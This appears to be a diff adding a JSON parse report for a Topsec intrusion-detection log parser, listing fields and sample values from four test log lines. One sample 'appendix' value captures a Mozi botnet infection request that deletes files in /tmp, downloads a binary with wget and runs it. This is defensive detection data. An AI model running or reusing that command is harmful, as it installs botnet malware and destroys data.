@@ -1,0 +1,1253 @@
+{
+  "package": "topas_topsentry",
+  "wpl": "models/wpl/topas_topsentry/parse.wpl",
+  "sample": "data/in_dat/topas_topsentry/gen.dat",
+  "sample_sha256": "6ed1c9356e20c781265a5a4461913f0a58088cd5d0800ee4a1a0731b2c9f6709",
+  "input_count": 4,
+  "parse_ok": 3,
+  "parse_fail": 1,
+  "parse_not_run": 0,
+  "wpl_rules": {
+    "topas_topsentry_security_threat": [
+      "app",
+      "app_pro",
+      "appendix",
+      "att_group",
+      "client",
+      "confidence",
+      "cve",
+      "ddev",
+      "dev_id",
+      "dev_ip",
+      "dev_name",
+      "dev_type",
+      "dgeo",
+      "dip",
+      "dipv6",
+      "direction",
+      "dmac",
+      "domain",
+      "dport",
+      "extension1",
+      "extension2",
+      "extension3",
+      "extension4",
+      "extension5",
+      "extension6",
+      "extension7",
+      "extension8",
+      "file",
+      "file_hash_alg",
+      "file_name",
+      "filesize",
+      "filetype",
+      "fingerprint",
+      "index",
+      "ioc",
+      "ioc_type",
+      "kill_chain",
+      "level",
+      "malware_family",
+      "md5",
+      "method",
+      "msg",
+      "op",
+      "policy",
+      "proto",
+      "recorder",
+      "repeat",
+      "req_body",
+      "req_header",
+      "resp_body",
+      "resp_header",
+      "response_code",
+      "result",
+      "rule",
+      "sdev",
+      "server",
+      "sgeo",
+      "sha1",
+      "sha256",
+      "sid",
+      "sip",
+      "sipv6",
+      "smac",
+      "sport",
+      "sub_type",
+      "time",
+      "type",
+      "vendor",
+      "vid",
+      "x_forwarded_for",
+      "x_real_ip"
+    ]
+  },
+  "fields": {
+    "app": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "HTTP",
+        "Others",
+        "HTTP 上传"
+      ],
+      "oml_read": true
+    },
+    "app_pro": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "1",
+        "0"
+      ],
+      "oml_read": true
+    },
+    "appendix": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "http://35.239.54.145:80/shell?cd+/tmp;rm+-rf+*;wget+http://192.168.1.1:8088/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws",
+        "",
+        "http://172.7.77.106/"
+      ],
+      "oml_read": true
+    },
+    "att_group": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "client": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "---,Hello, world",
+        "",
+        "---,curl/7.74.0"
+      ],
+      "oml_read": true
+    },
+    "confidence": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "1",
+        "0"
+      ],
+      "oml_read": true
+    },
+    "cve": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "ddev": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "dev_id": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "123456"
+      ],
+      "oml_read": true
+    },
+    "dev_ip": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "11.0.27.5"
+      ],
+      "oml_read": true
+    },
+    "dev_name": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "TopsecOS"
+      ],
+      "oml_read": true
+    },
+    "dev_type": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "1"
+      ],
+      "oml_read": true
+    },
+    "dgeo": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "美国",
+        "Private IP"
+      ],
+      "oml_read": true
+    },
+    "dip": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "11.0.27.5"
+      ],
+      "oml_read": true
+    },
+    "dipv6": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "direction": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "s2c",
+        "",
+        "c2s"
+      ],
+      "oml_read": true
+    },
+    "dmac": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "48:2C:D0:49:8F:D9",
+        "00:0C:29:71:62:F3",
+        "00:0C:29:FD:AA:CB"
+      ],
+      "oml_read": true
+    },
+    "domain": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "vulnerable.site.comtools",
+        "35.239.54.145:80",
+        ""
+      ],
+      "oml_read": true
+    },
+    "dport": {
+      "runtime_types": [
+        "digit"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "80"
+      ],
+      "oml_read": true
+    },
+    "extension1": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "",
+        "RQAANOpKQABABnEsrBBDZKwQQ8g="
+      ],
+      "oml_read": true
+    },
+    "extension2": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "extension3": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "extension4": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "extension5": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "extension6": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "extension7": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "extension8": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "file": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "fingerprint": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "payload,474554#http_uri,77676574#http_uri,4D6F7A69#payload,557365722D4167656E743A2048656C6C6F2C20776F726C64#",
+        "",
+        "payload,617370#"
+      ],
+      "oml_read": true
+    },
+    "index": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "301"
+      ],
+      "oml_read": true
+    },
+    "ioc": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "ioc_type": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "kill_chain": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "4",
+        "6",
+        "0"
+      ],
+      "oml_read": true
+    },
+    "level": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "2",
+        "1"
+      ],
+      "oml_read": true
+    },
+    "malware_family": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "method": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "GET",
+        "",
+        "POST"
+      ],
+      "oml_read": true
+    },
+    "msg": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "发现 Mozi 僵尸网络传播",
+        "动态会话黑名单 [暴力破解, 目的IP:11.0.27.5]",
+        "发现上传非法类型文件(文件扩展名:asp)"
+      ],
+      "oml_read": true
+    },
+    "op": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "1",
+        "2"
+      ],
+      "oml_read": true
+    },
+    "policy": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "proto": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "2"
+      ],
+      "oml_read": true
+    },
+    "recorder": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "tvdevent",
+        "ipsipbw",
+        "ipsintranetdefence"
+      ],
+      "oml_read": true
+    },
+    "repeat": {
+      "runtime_types": [
+        "digit"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "1"
+      ],
+      "oml_read": true
+    },
+    "req_body": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "",
+        "<base64>"
+      ],
+      "oml_read": true
+    },
+    "req_header": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "<base64>",
+        ""
+      ],
+      "oml_read": true
+    },
+    "resp_body": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "resp_header": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "<base64>",
+        ""
+      ],
+      "oml_read": true
+    },
+    "response_code": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "301 Moved Permanently",
+        "",
+        "200 OK"
+      ],
+      "oml_read": true
+    },
+    "result": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "2",
+        "1"
+      ],
+      "oml_read": true
+    },
+    "rule": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "104173",
+        "",
+        "885298"
+      ],
+      "oml_read": true
+    },
+    "sdev": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "feth0"
+      ],
+      "oml_read": true
+    },
+    "server": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "---,Apache/2.4.29 (Ubuntu)",
+        "",
+        "---,Apache/2.2.22 (Ubuntu)"
+      ],
+      "oml_read": true
+    },
+    "sgeo": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "中国 北京市 海淀区",
+        "Private IP",
+        "美国"
+      ],
+      "oml_read": true
+    },
+    "sid": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "6641af3c00000e4",
+        "664eae16000006a",
+        "6641c564000209b"
+      ],
+      "oml_read": true
+    },
+    "sip": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "11.0.27.5"
+      ],
+      "oml_read": true
+    },
+    "sipv6": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "smac": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "E0:00:84:94:15:2A",
+        "00:0C:29:F1:4A:1D",
+        "00:0C:29:04:2D:FC"
+      ],
+      "oml_read": true
+    },
+    "sport": {
+      "runtime_types": [
+        "digit"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "52103",
+        "32858",
+        "39840"
+      ],
+      "oml_read": true
+    },
+    "sub_type": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "1899",
+        "2499",
+        "1303"
+      ],
+      "oml_read": true
+    },
+    "time": {
+      "runtime_types": [
+        "time"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "2026-09-02T14:12:12",
+        "2026-09-02T10:46:46",
+        "2026-09-02T15:46:44"
+      ],
+      "oml_read": true
+    },
+    "type": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "18",
+        "24",
+        "13"
+      ],
+      "oml_read": true
+    },
+    "vendor": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        "topsec"
+      ],
+      "oml_read": true
+    },
+    "vid": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "x_forwarded_for": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    },
+    "x_real_ip": {
+      "runtime_types": [
+        "chars"
+      ],
+      "observed_records": [
+        2,
+        3,
+        4
+      ],
+      "sample_values": [
+        ""
+      ],
+      "oml_read": true
+    }
+  },
+  "records": [
+    {
+      "line_no": 1,
+      "status": "FAIL",
+      "fields": [],
+      "error": "http://127.0.0.1:8081/api/debug/parse: HTTP 400: {\"success\":false,\"error\":{\"code\":\"biz.wpl_parse_error\",\"message\":\"WPL 解析失败\\n  -> Info: 解析深度: 1\\n规则 1 最深匹配字符序号 2。日志上下文:\\nvendor=\\\"topsec\\\" dev_ty…\\n ↑ This is the final matching position.\"}}"
+    },
+    {
+      "line_no": 2,
+      "status": "OK",
+      "fields": [
+        "vendor",
+        "dev_type",
+        "dev_name",
+        "dev_id",
+        "dev_ip",
+        "time",
+        "index",
+        "recorder",
+        "type",
+        "sub_type",
+        "level",
+        "sid",
+        "proto",
+        "sip",
+        "sport",
+        "dip",
+        "dport",
+        "sipv6",
+        "dipv6",
+        "vid",
+        "sdev",
+        "ddev",
+        "smac",
+        "dmac",
+        "op",
+        "rule",
+        "msg",
+        "repeat",
+        "cve",
+        "app_pro",
+        "app",
+        "method",
+        "appendix",
+        "response_code",
+        "file",
+        "client",
+        "server",
+        "sgeo",
+        "dgeo",
+        "result",
+        "x_forwarded_for",
+        "x_real_ip",
+        "direction",
+        "fingerprint",
+        "req_header",
+        "req_body",
+        "resp_header",
+        "resp_body",
+        "policy",
+        "confidence",
+        "kill_chain",
+        "malware_family",
+        "att_group",
+        "ioc",
+        "ioc_type",
+        "domain",
+        "extension1",
+        "extension2",
+        "extension3",
+        "extension4",
+        "extension5",
+        "extension6",
+        "extension7",
+        "extension8"
+      ]
+    },
+    {
+      "line_no": 3,
+      "status": "OK",
+      "fields": [
+        "vendor",
+        "dev_type",
+        "dev_name",
+        "dev_id",
+        "dev_ip",
+        "time",
+        "index",
+        "recorder",
+        "type",
+        "sub_type",
+        "level",
+        "sid",
+        "proto",
+        "sip",
+        "sport",
+        "dip",
+        "dport",
+        "sipv6",
+        "dipv6",
+        "vid",
+        "sdev",
+        "ddev",
+        "smac",
+        "dmac",
+        "op",
+        "rule",
+        "msg",
+        "repeat",
+        "cve",
+        "app_pro",
+        "app",
+        "method",
+        "appendix",
+        "response_code",
+        "file",
+        "client",
+        "server",
+        "sgeo",
+        "dgeo",
+        "result",
+        "x_forwarded_for",
+        "x_real_ip",
+        "direction",
+        "fingerprint",
+        "req_header",
+        "req_body",
+        "resp_header",
+        "resp_body",
+        "policy",
+        "confidence",
+        "kill_chain",
+        "malware_family",
+        "att_group",
+        "ioc",
+        "ioc_type",
+        "domain",
+        "extension1",
+        "extension2",
+        "extension3",
+        "extension4",
+        "extension5",
+        "extension6",
+        "extension7",
+        "extension8"
+      ]
+    },
+    {
+      "line_no": 4,
+      "status": "OK",
+      "fields": [
+        "vendor",
+        "dev_type",
+        "dev_name",
+        "dev_id",
+        "dev_ip",
+        "time",
+        "index",
+        "recorder",
+        "type",
+        "sub_type",
+        "level",
+        "sid",
+        "proto",
+        "sip",
+        "sport",
+        "dip",
+        "dport",
+        "sipv6",
+        "dipv6",
+        "vid",
+        "sdev",
+        "ddev",
+        "smac",
+        "dmac",
+        "op",
+        "rule",
+        "msg",
+        "repeat",
+        "cve",
+        "app_pro",
+        "app",
+        "method",
+        "appendix",
+        "response_code",
+        "file",
+        "client",
+        "server",
+        "sgeo",
+        "dgeo",
+        "result",
+        "x_forwarded_for",
+        "x_real_ip",
+        "direction",
+        "fingerprint",
+        "req_header",
+        "req_body",
+        "resp_header",
+        "resp_body",
+        "policy",
+        "confidence",
+        "kill_chain",
+        "malware_family",
+        "att_group",
+        "ioc",
+        "ioc_type",
+        "domain",
+        "extension1",
+        "extension2",
+        "extension3",
+        "extension4",
+        "extension5",
+        "extension6",
+        "extension7",
+        "extension8"
+      ]
+    }
+  ]
+}
